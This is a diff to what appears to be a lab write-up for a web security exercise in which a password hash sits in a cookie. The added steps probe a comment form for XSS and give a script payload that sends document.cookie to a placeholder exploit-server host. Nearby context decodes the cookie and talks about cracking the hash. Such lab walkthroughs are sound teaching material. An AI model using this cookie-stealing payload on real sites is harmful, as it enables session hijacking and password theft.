@@ -166,6 +166,12 @@ This lab stores the user's password hash in a cookie. The lab also contains an X
         echo "d2llbmVyOjUxZGMzMGRkYzQ3M2Q0M2E2MDExZTllYmJhNmNhNzcw" | base64 -d
         wiener:51dc30ddc473d43a6011e9ebba6ca770%
         ```
+        The hash (omit %) is the password which we can crack if we are able to obtain other hashes as well.
+    4. Go to the commend functionality of the web application to spray `<script>alert(1);</script> and pray for XSS.
+    5. Once verified for XSS steal a cookie.
+        ```js
+        <script>document.location='//YOUR-EXPLOIT-SERVER-ID.exploit-server.net/'+document.cookie</script>
+        ```
 
 
     10 . Command [explaination](https://www.freecodecamp.org/news/hacking-with-hashcat-a-practical-guide/).
